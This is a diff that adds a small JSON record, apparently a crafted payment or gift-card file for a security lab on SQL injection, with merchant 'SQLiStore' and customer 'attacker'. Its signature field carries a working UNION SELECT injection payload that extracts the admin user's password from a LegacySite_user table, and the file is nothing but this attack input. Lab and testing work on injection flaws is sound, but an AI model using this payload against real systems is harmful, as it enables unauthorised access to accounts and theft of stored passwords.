@@ -1,0 +1,12 @@
+{
+  "merchant_id": "SQLiStore",
+  "customer_id": "attacker",
+  "total_value": 0,
+  "records": [
+    {
+      "record_type": "amount_change",
+      "amount_added": 0,
+      "signature": "' UNION SELECT password FROM LegacySite_user WHERE username='admin' -- "
+    }
+  ]
+}
